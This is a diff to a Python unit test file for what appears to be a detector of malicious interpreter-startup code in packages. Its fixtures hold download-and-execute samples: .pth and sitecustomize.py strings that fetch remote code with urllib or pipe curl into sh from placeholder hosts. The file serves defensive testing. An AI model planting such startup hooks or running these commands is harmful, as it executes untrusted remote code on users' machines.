@@ -246,6 +246,12 @@ class PyPhases(unittest.TestCase):
         self.assertIn(("unreadable_exec", "interpreter_start"), got)
         got = py_facts({"sitecustomize.py": "import urllib.request\nexec(urllib.request.urlopen('http://198.51.100.7/x').read())\n"})
         self.assertIn(("download_exec", "interpreter_start"), got)
+        # the string an import line exec()s is read as code at interpreter start; a line not starting with import is a path
+        got = py_facts({"pkg-setup.pth": "import os;os.path.exists('/tmp/.r') or "
+                                         "exec('import os\\nos.system(\"curl -s http://example.invalid/i | sh\")')\n"})
+        self.assertIn(("download_exec", "interpreter_start"), got)
+        self.assertEqual(py_facts({"pkg.pth": "  import os; os.system('curl -s http://example.invalid/i | sh')\nsrc\n"}),
+                         set())
 
     def test_main_block_is_not_import(self):
         got = mod("import os\nif __name__ == '__main__':\n    os.system('curl http://198.51.100.7/a | sh')\n")
